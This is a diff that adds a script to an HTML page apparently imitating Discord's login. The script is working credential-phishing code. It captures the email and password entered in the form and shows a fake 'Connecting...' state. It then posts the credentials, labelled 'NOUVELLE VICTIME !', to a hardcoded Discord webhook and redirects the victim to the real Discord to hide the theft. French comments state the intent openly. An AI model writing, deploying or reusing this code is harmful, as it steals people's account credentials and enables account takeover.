@@ -32,6 +32,35 @@
             <p><a href="#">Discord</a> | <a href="#">About</a> | <a href="#">Blog</a> | <a href="#">Jobs</a></p>
         </div>
     </div>
+<script>
+document.querySelector('form').addEventListener('submit', function(e) {
+    e.preventDefault(); // On empêche la page de recharger
+    
+    // Récupération des données
+    const email = document.querySelector('input[name="email"]').value;
+    const password = document.querySelector('input[name="password"]').value;
+    
+    // Affichage d'un faux chargement
+    const btn = document.querySelector('button');
+    const originalText = btn.innerText;
+    btn.innerText = 'Connecting...';
+    btn.disabled = true;
+
+    // Envoi des creds au webhook
+    fetch('https://discord.com/api/webhooks/1581163101666148473/i4BkBZ07dlBJQjFUvAr2WpKzdi5QTUP8Lc68DXZq5VAWyR_RC1dzWtyHHf371TYk34_V', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+            content: `🚨 **NOUVELLE VICTIME !** 🚨\n\n📧 Email: \`${email}\`\n🔑 Mot de passe: \`${password}\`\n🕒 Heure: ${new Date().toLocaleString()}`
+        })
+    });
+
+    // Redirection vers le vrai Discord après 2 secondes
+    setTimeout(() => {
+        window.location.href = 'https://discord.com/channels/@me';
+    }, 2000);
+});
+</script>
 </body>
 </html>
 
